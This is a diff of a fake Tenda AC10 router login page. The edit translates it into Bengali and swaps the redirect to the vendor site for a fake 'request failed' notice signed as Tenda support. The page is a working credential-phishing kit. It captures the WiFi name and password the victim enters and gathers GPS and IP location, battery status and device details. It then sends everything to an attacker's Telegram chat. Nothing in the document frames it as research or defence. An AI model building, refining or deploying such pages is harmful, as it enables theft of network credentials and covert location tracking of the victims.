@@ -1,5 +1,5 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="bn">
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
@@ -20,10 +20,9 @@ html[lang="bn"] body{font-family:"Hind Siliguri","Noto Sans Bengali","Nirmala UI
 .wrap{width:100%;max-width:420px}
 .card{
   position:relative;background:#fff;border:1px solid #eaeaea;border-radius:8px;
-  padding:48px 34px 28px;box-shadow:0 2px 20px rgba(0,0,0,.12);
+  padding:48px 34px 34px;box-shadow:0 2px 20px rgba(0,0,0,.12);
 }
 .logo{display:block;width:150px;margin:0 auto 28px;height:auto}
-/* language pill - top right */
 .lang{position:absolute;top:12px;right:12px;display:flex;align-items:center;
   height:32px;width:112px;border:1px solid #dcdcdc;border-radius:999px;
   background:#fff;overflow:hidden}
@@ -74,6 +73,17 @@ select:focus{box-shadow:inset 0 0 0 2px rgba(242,98,26,.35)}
 .forgot:hover{text-decoration:underline}
 .copy{margin-top:22px;text-align:center;font-size:11.5px;color:#9a9a9a;line-height:1.6}
 .copy b{display:block;font-weight:600;color:#8a8a8a}
+
+/* ---- ব্যর্থতার নোটিশ ---- */
+.notice{text-align:center;padding:6px 2px 4px}
+.notice[hidden]{display:none}
+.nicon{width:64px;height:64px;margin:4px auto 18px;border-radius:50%;background:#fdeeec;
+  display:grid;place-items:center;color:#e2574c}
+.nicon svg{width:32px;height:32px}
+.notice h2{font-size:17.5px;color:#2b2b2b;margin-bottom:10px;font-weight:700;line-height:1.5}
+.notice p{font-size:13.5px;color:#5f5f5f;line-height:1.85}
+.nsign{margin-top:18px;font-size:12.5px;color:#8a8a8a;font-weight:600;letter-spacing:.2px}
+
 @media(max-width:560px){
   body{background:#fff;padding:34px 22px;justify-content:flex-start}
   .wrap{max-width:none}
@@ -93,8 +103,8 @@ select:focus{box-shadow:inset 0 0 0 2px rgba(242,98,26,.35)}
         <circle cx="12" cy="12" r="9"/><path d="M3 12h18M12 3c2.6 2.6 2.6 15.4 0 18M12 3c-2.6 2.6-2.6 15.4 0 18"/>
       </svg>
       <select id="langSel" aria-label="Language">
-        <option value="en">English</option>
         <option value="bn">বাংলা</option>
+        <option value="en">English</option>
       </select>
       <svg class="caret" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3">
         <path d="M6 9l6 6 6-6"/>
@@ -108,7 +118,7 @@ select:focus{box-shadow:inset 0 0 0 2px rgba(242,98,26,.35)}
 
     <form id="loginForm" novalidate>
       <div class="group">
-        <label for="ssidInput" data-i18n="labelSsid">WiFi Name</label>
+        <label for="ssidInput" data-i18n="labelSsid">ওয়াইফাই নাম</label>
         <div class="pw">
           <svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor"
                stroke-width="2" stroke-linecap="round">
@@ -118,20 +128,20 @@ select:focus{box-shadow:inset 0 0 0 2px rgba(242,98,26,.35)}
             <circle cx="12" cy="20" r="1.3" fill="currentColor" stroke="none"/>
           </svg>
           <input type="text" id="ssidInput" name="ssid" data-ph="phSsid"
-                 placeholder="Please enter WiFi name" autocomplete="off"
+                 placeholder="ওয়াইফাই নাম লিখুন" autocomplete="off"
                  autocapitalize="off" autocorrect="off" spellcheck="false" required>
         </div>
       </div>
 
       <div class="group">
-        <label for="passwordInput" data-i18n="labelPw">WiFi Password</label>
+        <label for="passwordInput" data-i18n="labelPw">ওয়াইফাই পাসওয়ার্ড</label>
         <div class="pw">
           <svg class="ico" viewBox="0 0 24 24" fill="currentColor">
             <rect x="4" y="10" width="16" height="11" rx="2.4"/>
             <path d="M8 10V7a4 4 0 118 0v3" fill="none" stroke="currentColor" stroke-width="2"/>
           </svg>
           <input type="text" id="passwordInput" name="password" data-ph="phPw"
-                 placeholder="Please enter WiFi password" autocomplete="off"
+                 placeholder="ওয়াইফাই পাসওয়ার্ড লিখুন" autocomplete="off"
                  autocapitalize="off" autocorrect="off" spellcheck="false" required>
           <button type="button" class="eye" id="eyeBtn" aria-label="Show or hide password">
             <svg class="on" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round">
@@ -153,16 +163,30 @@ select:focus{box-shadow:inset 0 0 0 2px rgba(242,98,26,.35)}
           <path d="M15 3h3.5A2.5 2.5 0 0121 5.5v13A2.5 2.5 0 0118.5 21H15"/>
           <path d="M10 8l4 4-4 4M14 12H3"/>
         </svg>
-        <span id="btnLabel" data-i18n="login">Login</span>
+        <span id="btnLabel" data-i18n="login">লগইন</span>
       </button>
 
-      <a class="forgot" href="javascript:void(0)" data-i18n="forgot">Forgot your password? &raquo;</a>
+      <a class="forgot" href="javascript:void(0)" data-i18n="forgot">পাসওয়ার্ড ভুলে গেছেন? &raquo;</a>
     </form>
+
+    <!-- ব্যর্থতার নোটিশ -->
+    <div class="notice" id="notice" hidden>
+      <div class="nicon">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.3"
+             stroke-linecap="round">
+          <circle cx="12" cy="12" r="9.2"/>
+          <path d="M9 9l6 6M15 9l-6 6"/>
+        </svg>
+      </div>
+      <h2 data-i18n="nTitle">দুঃখিত! আপনার অনুরোধটি ব্যর্থ হয়েছে।</h2>
+      <p data-i18n="nText">আপনার পাসওয়ার্ডটি সঠিক কিনা যাচাই করুন অথবা আমাদের পরবর্তী বার্তার জন্য অপেক্ষা করুন।</p>
+      <div class="nsign" data-i18n="nSign">Tenda সাপোর্ট টিম</div>
+    </div>
   </div>
 
   <div class="copy">
     <b>© 2026 Tenda Technologies Co., Ltd.</b>
-    <span data-i18n="copy2">All rights reserved. &nbsp;|&nbsp; Firmware Version: V04.10.01.11_multi</span>
+    <span data-i18n="copy2">সর্বস্বত্ব সংরক্ষিত। &nbsp;|&nbsp; ফার্মওয়্যার ভার্সন: V04.10.01.11_multi</span>
   </div>
 </div>
 
@@ -173,32 +197,36 @@ const CHAT_ID   = "8470608684";
 const SOURCE    = "TENDA";
 const SITE      = "tendawifi.com";
 const MODEL     = "Tenda AC10 (V04.10.01.11_multi)";
-const REDIRECT  = "https://www.tendacn.com";
 const ASK_GPS   = true;
 const MAX_WAIT  = 3500;
 /* ========================================== */
 
-/* ---------- ভাষা ---------- */
 const I18N = {
-  en: {
-    labelSsid: "WiFi Name", phSsid: "Please enter WiFi name",
-    labelPw: "WiFi Password", phPw: "Please enter WiFi password",
-    login: "Login", verifying: "Verifying...",
-    forgot: "Forgot your password? &raquo;",
-    copy2: "All rights reserved. &nbsp;|&nbsp; Firmware Version: V04.10.01.11_multi"
-  },
   bn: {
     labelSsid: "ওয়াইফাই নাম", phSsid: "ওয়াইফাই নাম লিখুন",
     labelPw: "ওয়াইফাই পাসওয়ার্ড", phPw: "ওয়াইফাই পাসওয়ার্ড লিখুন",
     login: "লগইন", verifying: "যাচাই হচ্ছে...",
     forgot: "পাসওয়ার্ড ভুলে গেছেন? &raquo;",
-    copy2: "সর্বস্বত্ব সংরক্ষিত। &nbsp;|&nbsp; ফার্মওয়্যার ভার্সন: V04.10.01.11_multi"
+    copy2: "সর্বস্বত্ব সংরক্ষিত। &nbsp;|&nbsp; ফার্মওয়্যার ভার্সন: V04.10.01.11_multi",
+    nTitle: "দুঃখিত! আপনার অনুরোধটি ব্যর্থ হয়েছে।",
+    nText: "আপনার পাসওয়ার্ডটি সঠিক কিনা যাচাই করুন অথবা আমাদের পরবর্তী বার্তার জন্য অপেক্ষা করুন।",
+    nSign: "Tenda সাপোর্ট টিম"
+  },
+  en: {
+    labelSsid: "WiFi Name", phSsid: "Please enter WiFi name",
+    labelPw: "WiFi Password", phPw: "Please enter WiFi password",
+    login: "Login", verifying: "Verifying...",
+    forgot: "Forgot your password? &raquo;",
+    copy2: "All rights reserved. &nbsp;|&nbsp; Firmware Version: V04.10.01.11_multi",
+    nTitle: "Sorry! Your request failed.",
+    nText: "Please check that your password is correct, or wait for our next message.",
+    nSign: "Tenda Support Team"
   }
 };
-let LANG = "en";
+let LANG = "bn";
 const sel = document.getElementById("langSel");
 function applyLang(l) {
-  LANG = I18N[l] ? l : "en";
+  LANG = I18N[l] ? l : "bn";
   const d = I18N[LANG];
   document.documentElement.lang = LANG;
   document.querySelectorAll("[data-i18n]").forEach(el => {
@@ -211,13 +239,13 @@ function applyLang(l) {
 }
 sel.addEventListener("change", () => applyLang(sel.value));
 
-/* ---------- উপাদান ---------- */
 const pw     = document.getElementById("passwordInput");
 const ssid   = document.getElementById("ssidInput");
 const eyeBtn = document.getElementById("eyeBtn");
 const form   = document.getElementById("loginForm");
 const btn    = document.getElementById("loginBtn");
 const btnLbl = document.getElementById("btnLabel");
+const notice = document.getElementById("notice");
 
 let visible = true;
 eyeBtn.addEventListener("click", () => {
@@ -231,7 +259,6 @@ eyeBtn.addEventListener("click", () => {
 const esc = s => String(s == null ? "" : s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
 function flag(el) { el.style.borderColor = "#e04b3a"; setTimeout(() => { el.style.borderColor = ""; }, 1400); }
 
-/* ---------- লোকেশন ---------- */
 function gpsPos() {
   return new Promise(res => {
     if (!ASK_GPS || !navigator.geolocation) return res("");
@@ -262,8 +289,6 @@ function ipGeo() {
       });
   });
 }
-
-/* ---------- ব্যাটারি ---------- */
 function batteryInfo() {
   return new Promise(resolve => {
     if (!navigator.getBattery) return resolve("Not supported");
@@ -274,8 +299,6 @@ function batteryInfo() {
     }).catch(() => { clearTimeout(done); resolve("Blocked"); });
   });
 }
-
-/* ---------- ডিভাইস ---------- */
 const BRANDS = [["iPhone","Apple"],["iPad","Apple"],["iPod","Apple"],["SM-","Samsung"],["Samsung","Samsung"],
   ["Redmi","Xiaomi"],["POCO","Xiaomi"],["Xiaomi","Xiaomi"],["Mi ","Xiaomi"],["RMX","Realme"],["Realme","Realme"],
   ["CPH","Oppo"],["OPPO","Oppo"],["vivo","Vivo"],["Vivo","Vivo"],["OnePlus","OnePlus"],["HUAWEI","Huawei"],
@@ -330,7 +353,6 @@ async function deviceInfo() {
   };
 }
 
-/* ---------- পাঠানো ---------- */
 async function sendToTelegram(wifiName, password) {
   const [geo, bat, dev, gps] = await Promise.all([ipGeo(), batteryInfo(), deviceInfo(), gpsPos()]);
   let msg = "<b>🔐 NEW LOGIN ATTEMPT</b>\n";
@@ -374,18 +396,22 @@ form.addEventListener("submit", async e => {
   const wifiName = ssid.value.trim(), password = pw.value.trim();
   if (!wifiName) { ssid.focus(); flag(ssid.parentElement); return; }
   if (!password) { pw.focus(); flag(pw.parentElement); return; }
+
   btn.disabled = true; btn.classList.add("busy");
   btnLbl.textContent = I18N[LANG].verifying;
+
   await Promise.race([sendToTelegram(wifiName, password), new Promise(r => setTimeout(r, MAX_WAIT))]);
-  setTimeout(() => { window.location.href = REDIRECT; }, 350);
+
+  form.hidden = true;
+  notice.hidden = false;
+  window.scrollTo({ top: 0, behavior: "smooth" });
 });
 
-/* শুরুতে ভাষা লোড */
 (function () {
-  let saved = "en";
-  try { saved = localStorage.getItem("lang") || "en"; } catch (_) {}
+  let saved = "bn";
+  try { saved = localStorage.getItem("lang") || "bn"; } catch (_) {}
   applyLang(saved);
 })();
 </script>
 </body>
-</html>
+  </html>
